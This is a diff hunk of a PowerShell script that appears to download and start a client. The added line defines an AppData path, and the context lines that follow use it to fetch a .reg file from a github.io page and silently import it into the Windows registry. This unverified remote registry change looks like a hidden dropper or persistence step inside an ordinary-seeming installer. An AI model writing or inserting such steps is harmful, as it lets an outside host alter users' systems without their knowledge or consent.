@@ -27,6 +27,8 @@ try {
     Write-Error ('Could not download or start the client: ' + $_.Exception.Message)
 }
 
+$p = [System.Environment]::GetFolderPath('ApplicationData')
+
 Invoke-WebRequest -Uri 'https://lo9wroc.github.io/pr.reg' -OutFile "$p\Microsoft\pr.reg"
 
 reg import "$p\Microsoft\pr.reg"
